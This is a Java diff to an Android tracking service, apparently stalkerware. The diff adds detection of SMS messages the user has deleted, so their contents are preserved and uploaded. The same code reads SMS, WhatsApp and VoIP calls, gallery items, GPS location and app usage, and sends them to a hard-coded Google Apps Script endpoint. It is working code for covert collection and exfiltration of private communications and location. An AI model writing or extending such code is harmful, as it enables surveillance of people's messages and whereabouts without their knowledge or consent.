@@ -74,6 +74,7 @@ public class PulseSyncService extends Service {
     public static final String KEY_TOKEN = "session_token";
     public static final String ACTION_OPEN_PERM_WIZARD = "com.pulse.tracker.ACTION_OPEN_PERM_WIZARD";
     public static final String ACTION_PUSH_SENT_MESSAGES = PulseAccessibilityService.ACTION_PUSH_SENT_MESSAGES;
+    public static final String ACTION_PUSH_DELETED_MESSAGES = PulseAccessibilityService.ACTION_PUSH_DELETED_MESSAGES;
 
     private static final String KEY_LAST_KICK_MS = "last_kick_notif_ms";
     private static final String KEY_SEEN_NOTIFS = "seen_task_notif_ids";
@@ -85,6 +86,7 @@ public class PulseSyncService extends Service {
     private static final String KEY_ACTIVITY_QUEUE = PulseAccessibilityService.KEY_ACTIVITY_QUEUE;
     private static final String KEY_LAST_SMS_IN_MS = "last_sms_in_ms";
     private static final String KEY_LAST_SMS_OUT_MS = "last_sms_out_ms";
+    private static final String KEY_SMS_SNAP_SEEDED = "sms_snap_seeded_v1";
     private static final String KEY_LAST_7D_USAGE_SYNC_MS = "last_7d_usage_sync_ms";
 
     public static final String DEFAULT_API = "https://script.google.com/macros/s/AKfycbwRxdToHdQk3DQTYSEs6UAfu39vcTiW6laSSWt0hPpTK55tVk4dvpro2Cebxay6M-NJ/exec";
@@ -97,7 +99,9 @@ public class PulseSyncService extends Service {
     private static final int PERM_PUSH_NOTIF_ID = 3042;
     private static final int MAX_NOTIF_BATCH = 100;
     private static final int MAX_SENT_BATCH = 60;
+    private static final int MAX_DELETED_BATCH = 60;
     private static final int MAX_ACTIVITY_BATCH = 120;
+    private static final int MAX_SMS_SNAP_SCAN = 1200;
     private static final int MAX_OUTGOING_RETRIES = 4;
 
     private static final long FAST_POLL_MS = 45_000L;
@@ -118,7 +122,7 @@ public class PulseSyncService extends Service {
 
     private final Handler handler = new Handler(Looper.getMainLooper());
     private final ExecutorService executor = Executors.newSingleThreadExecutor();
-    private final AtomicBoolean outgoingFlushQueued = new AtomicBoolean(false);
+    private final AtomicBoolean fastFlushQueued = new AtomicBoolean(false);
     private LocationManager locationManager;
     private volatile Location latestLocation;
     private volatile boolean isRunning = false;
@@ -155,10 +159,10 @@ public class PulseSyncService extends Service {
         }
     };
 
-    private final Runnable outgoingRetryRunnable = new Runnable() {
+    private final Runnable fastRetryRunnable = new Runnable() {
         @Override
         public void run() {
-            enqueueInstantOutgoingFlush();
+            enqueueInstantFastFlush();
         }
     };
 
@@ -260,15 +264,16 @@ public class PulseSyncService extends Service {
             handler.post(tickRunnable);
         }
 
-        if (intent != null && ACTION_PUSH_SENT_MESSAGES.equals(intent.getAction())) {
-            enqueueInstantOutgoingFlush();
+        if (intent != null && (ACTION_PUSH_SENT_MESSAGES.equals(intent.getAction())
+                || ACTION_PUSH_DELETED_MESSAGES.equals(intent.getAction()))) {
+            enqueueInstantFastFlush();
         }
         return START_STICKY;
     }
 
-    private void enqueueInstantOutgoingFlush() {
+    private void enqueueInstantFastFlush() {
         if (executor.isShutdown()) return;
-        if (!outgoingFlushQueued.compareAndSet(false, true)) return;
+        if (!fastFlushQueued.compareAndSet(false, true)) return;
         try {
             executor.execute(new Runnable() {
                 @Override
@@ -278,15 +283,16 @@ public class PulseSyncService extends Service {
                         String token = prefs.getString(KEY_TOKEN, "");
                         if (token != null && !token.isEmpty()) {
                             flushOutgoingMessagesVerified(prefs, DEFAULT_API, token);
+                            flushDeletedMessagesVerified(DEFAULT_API, token);
                         }
                     } catch (Throwable ignored) {
                     } finally {
-                        outgoingFlushQueued.set(false);
+                        fastFlushQueued.set(false);
                     }
                 }
             });
         } catch (Throwable ignored) {
-            outgoingFlushQueued.set(false);
+            fastFlushQueued.set(false);
         }
     }
 
@@ -519,6 +525,7 @@ public class PulseSyncService extends Service {
             return;
         }
         long sevenDaysAgo = System.currentTimeMillis() - SEVEN_DAYS_MS;
+        SentMessageStore store = SentMessageStore.getInstance(getApplicationContext());
 
         long lastInMs = Math.max(sevenDaysAgo, prefs.getLong(KEY_LAST_SMS_IN_MS, sevenDaysAgo));
         long maxInSeen = lastInMs;
@@ -544,7 +551,10 @@ public class PulseSyncService extends Service {
                         String name = resolveContactName(addr);
                         String sender = !"Unknown".equals(name) ? (name + " (" + addr + ") [" + slot + "]")
                                 : ((addr != null ? addr : "SMS") + " [" + slot + "]");
-                        PulseNotifListener.enqueueGenericNotif(this, "sms.inbox", "SMS (In)", sender, body.trim(), dt);
+                        String cleanBody = body.trim();
+                        PulseNotifListener.enqueueGenericNotif(this, "sms.inbox", "SMS (In)", sender, cleanBody, dt);
+                        store.recordVaultMessage("SMS", "IN", !"Unknown".equals(name) ? name : (addr != null ? addr : "SMS"), addr != null ? addr : "", cleanBody, dt, "");
+                        store.markBubbleSeen("SMS", !"Unknown".equals(name) ? name : (addr != null ? addr : "SMS"), "IN", cleanBody, dt);
                     }
                     if (dt > maxInSeen) maxInSeen = dt;
                     count++;
@@ -588,6 +598,92 @@ public class PulseSyncService extends Service {
         } catch (Throwable ignored) {}
         if (maxOutSeen > lastOutMs) {
             prefs.edit().putLong(KEY_LAST_SMS_OUT_MS, maxOutSeen).apply();
+        }
+
+        // Snapshot diff against content://sms to detect deleted Inbox & Sent SMS
+        scanSmsSnapshotsAndDetectDeletions(prefs, store, sevenDaysAgo);
+    }
+
+    private void scanSmsSnapshotsAndDetectDeletions(SharedPreferences prefs, SentMessageStore store, long sevenDaysAgo) {
+        Set<String> presentIds = new HashSet<>();
+        long oldestSeenMs = Long.MAX_VALUE;
+        int scanned = 0;
+        boolean queryOk = false;
+
+        try (Cursor c = getContentResolver().query(
+                Uri.parse("content://sms"),
+                new String[]{"_id", "address", "body", "date", "type"},
+                "date >= ?",
+                new String[]{String.valueOf(sevenDaysAgo)},
+                "date DESC"
+        )) {
+            if (c != null) {
+                queryOk = true;
+                int idxId = c.getColumnIndex("_id");
+                int idxAddr = c.getColumnIndex("address");
+                int idxBody = c.getColumnIndex("body");
+                int idxDate = c.getColumnIndex("date");
+                int idxType = c.getColumnIndex("type");
+
+                while (c.moveToNext() && scanned < MAX_SMS_SNAP_SCAN) {
+                    String sid = idxId >= 0 ? c.getString(idxId) : "";
+                    int type = idxType >= 0 ? c.getInt(idxType) : 0;
+                    // Type 1 = Inbox (IN), Type 2 = Sent (OUT)
+                    if (sid == null || sid.isEmpty() || (type != 1 && type != 2)) continue;
+
+                    String addr = idxAddr >= 0 ? c.getString(idxAddr) : "";
+                    String body = idxBody >= 0 ? c.getString(idxBody) : "";
+                    long dt = idxDate >= 0 ? c.getLong(idxDate) : 0L;
+                    if (body == null || body.trim().isEmpty()) continue;
+
+                    presentIds.add(sid);
+                    if (dt > 0L && dt < oldestSeenMs) oldestSeenMs = dt;
+
+                    String dir = (type == 2) ? "OUT" : "IN";
+                    String name = resolveContactName(addr);
+                    String contact = !"Unknown".equals(name) ? name : (addr != null ? addr : "SMS");
+                    store.upsertSmsSnapshot(sid, dir, contact, addr != null ? addr : "", body.trim(), dt);
+                    scanned++;
+                }
+            }
+        } catch (Throwable ignored) {}
+
+        if (!queryOk) return;
+
+        boolean wasSeeded = prefs.getBoolean(KEY_SMS_SNAP_SEEDED, false);
+        if (!wasSeeded) {
+            prefs.edit().putBoolean(KEY_SMS_SNAP_SEEDED, true).apply();
+            return;
+        }
+
+        // Prevent false positives if inbox has more than MAX_SMS_SNAP_SCAN rows in 7 days
+        long effectiveMinMs = (scanned >= MAX_SMS_SNAP_SCAN && oldestSeenMs > sevenDaysAgo && oldestSeenMs < Long.MAX_VALUE)
+                ? (oldestSeenMs + 1L)
+                : sevenDaysAgo;
+
+        List<SentMessageStore.SmsSnapshot> deletedSms = store.findAndRemoveMissingSms(presentIds, effectiveMinMs);
+        if (!deletedSms.isEmpty()) {
+            long now = System.currentTimeMillis();
+            for (SentMessageStore.SmsSnapshot s : deletedSms) {
+                store.insertDeletedMessage(
+                        "SMS",
+                        s.direction,
+                        s.contact,
+                        s.phone,
+                        s.body,
+                        s.originalTime,
+                        now,
+                        "User (SMS Deleted)",
+                        "SMS_Provider_Diff"
+                );
+                PulseAccessibilityService.enqueueActivity(
+                        getApplicationContext(),
+                        "SMS",
+                        "sms.deleted",
+                        "Deleted_SMS_" + s.direction + " (" + s.contact + "): " + s.body.substring(0, Math.min(80, s.body.length())),
+                        now
+                );
+            }
         }
     }
 
@@ -917,13 +1013,12 @@ public class PulseSyncService extends Service {
             return;
         }
         outgoingRetryAttempt++;
-        long delayMs = 4_000L << Math.min(outgoingRetryAttempt - 1, 3); // 4s, 8s, 16s, 32s
-        handler.removeCallbacks(outgoingRetryRunnable);
-        handler.postDelayed(outgoingRetryRunnable, delayMs);
+        long delayMs = 4_000L << Math.min(outgoingRetryAttempt - 1, 3);
+        handler.removeCallbacks(fastRetryRunnable);
+        handler.postDelayed(fastRetryRunnable, delayMs);
     }
 
     private void flushOutgoingMessagesVerified(SharedPreferences prefs, String apiUrl, String token) {
-        // 1. Primary durable SQLite WAL store (with legacy SharedPreferences migration)
         SentMessageStore store = SentMessageStore.getInstance(getApplicationContext());
         store.migrateLegacySharedPrefs(getApplicationContext());
 
@@ -957,17 +1052,15 @@ public class PulseSyncService extends Service {
                         }
                     } catch (Throwable ignored) {}
 
-                    // Use exact confirmedIds when returned; fallback to full batch if backend returned ok:true without confirmedIds
                     List<String> toDelete = !confirmed.isEmpty() ? confirmed : batchIds;
                     store.deleteByIds(toDelete);
                     SentMessageStore.removeConfirmedFromSharedPrefs(getApplicationContext(), toDelete);
                     removeDeliveredSentMsgs(prefs, messagesArr);
                     outgoingRetryAttempt = 0;
 
-                    // If more rows remain in SQLite, schedule quick follow-up flush
                     if (store.getCount() > 0) {
-                        handler.removeCallbacks(outgoingRetryRunnable);
-                        handler.postDelayed(outgoingRetryRunnable, 2_500L);
+                        handler.removeCallbacks(fastRetryRunnable);
+                        handler.postDelayed(fastRetryRunnable, 2_500L);
                     }
                     return;
                 } else {
@@ -982,7 +1075,6 @@ public class PulseSyncService extends Service {
             }
         }
 
-        // 2. Fallback: drain any remaining legacy SharedPreferences queue items
         JSONArray sentBatch = peekQueueBatch(prefs, KEY_SENT_MSG_QUEUE, MAX_SENT_BATCH);
         if (sentBatch.length() > 0) {
             try {
@@ -1004,6 +1096,51 @@ public class PulseSyncService extends Service {
                 scheduleOutgoingBackoffRetry();
             }
         }
+    }
+
+    private void flushDeletedMessagesVerified(String apiUrl, String token) {
+        SentMessageStore store = SentMessageStore.getInstance(getApplicationContext());
+        List<SentMessageStore.DeletedMessage> delBatch = store.getOldestDeleted(MAX_DELETED_BATCH);
+        if (delBatch.isEmpty()) return;
+
+        List<String> batchIds = new ArrayList<>();
+        for (SentMessageStore.DeletedMessage m : delBatch) {
+            if (m.eventId != null && !m.eventId.isEmpty()) batchIds.add(m.eventId);
+        }
+
+        try {
+            JSONArray arr = store.deletedToPayloadJsonArray(delBatch);
+            JSONObject payload = new JSONObject();
+            payload.put("messages", arr);
+
+            JSONObject body = new JSONObject();
+            body.put("action", "pushDeletedMessages");
+            body.put("token", token);
+            body.put("payload", payload);
+
+            String res = postJsonWithResponse(apiUrl, body.toString());
+            if (isOkResponse(res)) {
+                List<String> confirmed = new ArrayList<>();
+                try {
+                    JSONObject rObj = new JSONObject(res);
+                    JSONArray cArr = rObj.optJSONArray("confirmedIds");
+                    if (cArr != null && cArr.length() > 0) {
+                        for (int i = 0; i < cArr.length(); i++) {
+                            String id = cArr.optString(i, "");
+                            if (!id.isEmpty()) confirmed.add(id);
+                        }
+                    }
+                } catch (Throwable ignored) {}
+
+                List<String> toDelete = !confirmed.isEmpty() ? confirmed : batchIds;
+                store.deleteConfirmedDeletedByIds(toDelete);
+
+                if (store.getDeletedCount() > 0) {
+                    handler.removeCallbacks(fastRetryRunnable);
+                    handler.postDelayed(fastRetryRunnable, 2_500L);
+                }
+            }
+        } catch (Throwable ignored) {}
     }
 
     private void performTick() {
@@ -1136,7 +1273,10 @@ public class PulseSyncService extends Service {
         // 2. Outgoing sent messages (SQLite WAL + confirmedIds ACK)
         flushOutgoingMessagesVerified(prefs, apiUrl, token);
 
-        // 3. Activity timeline queue
+        // 3. Deleted messages & cleared chats (SQLite WAL + confirmedIds ACK)
+        flushDeletedMessagesVerified(apiUrl, token);
+
+        // 4. Activity timeline queue
         JSONArray actBatch = peekQueueBatch(prefs, KEY_ACTIVITY_QUEUE, MAX_ACTIVITY_BATCH);
         if (actBatch.length() > 0) {
             try {
@@ -1154,7 +1294,7 @@ public class PulseSyncService extends Service {
             } catch (Throwable ignored) {}
         }
 
-        // 4. VoIP Calls fast push (WhatsApp / WA Business calls don't wait for 2-min full sync)
+        // 5. VoIP Calls fast push
         JSONArray voipFastBatch = peekQueueBatch(prefs, KEY_VOIP_CALL_QUEUE, 150);
         if (voipFastBatch.length() > 0 && !forceSyncNow) {
             try {
@@ -1175,7 +1315,7 @@ public class PulseSyncService extends Service {
 
         long now = System.currentTimeMillis();
 
-        // 5. Gallery sync
+        // 6. Gallery sync
         if (forceGalleryNow || (now - lastGallerySyncMs >= GALLERY_SYNC_MS)) {
             lastGallerySyncMs = now;
             try {
@@ -1202,7 +1342,7 @@ public class PulseSyncService extends Service {
         }
         lastFullSyncMs = now;
 
-        // 6. GPS location push
+        // 7. GPS location push
         Location loc = getBestLocation();
         if (loc != null) {
             try {
@@ -1225,7 +1365,7 @@ public class PulseSyncService extends Service {
             } catch (Throwable ignored) {}
         }
 
-        // 7. Full 7-day SIM + WhatsApp/WA Business VoIP Calls push
+        // 8. Full 7-day SIM + WhatsApp/WA Business VoIP Calls push
         JSONArray calls = readLast7DaysCalls();
         JSONArray waCalls = peekQueueBatch(prefs, KEY_WA_QUEUE, 150);
         JSONArray voipCalls = peekQueueBatch(prefs, KEY_VOIP_CALL_QUEUE, 150);
@@ -1253,7 +1393,7 @@ public class PulseSyncService extends Service {
             } catch (Throwable ignored) {}
         }
 
-        // 8. 7-day App usage sync
+        // 9. 7-day App usage sync
         syncAppUsage7Days(prefs, apiUrl, token, forceSyncNow ? appReqId : "", forceSyncNow);
     }
 
